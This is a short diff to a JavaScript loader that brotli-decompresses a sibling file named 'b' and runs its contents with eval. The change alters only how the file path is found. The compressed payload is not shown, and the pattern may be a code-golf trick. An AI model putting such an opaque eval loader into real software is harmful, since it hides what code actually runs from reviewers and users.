@@ -1,2 +1,2 @@
-import f from"fs";import q from"zlib"
-eval(q.brotliDecompressSync(f.readFileSync(import.meta.dirname+'/b'))+'')
+import f from"fs";import{brotliDecompressSync as d}from"zlib"
+eval(d(f.readFileSync(process.argv[1].slice(0,-7)+'b'))+'')
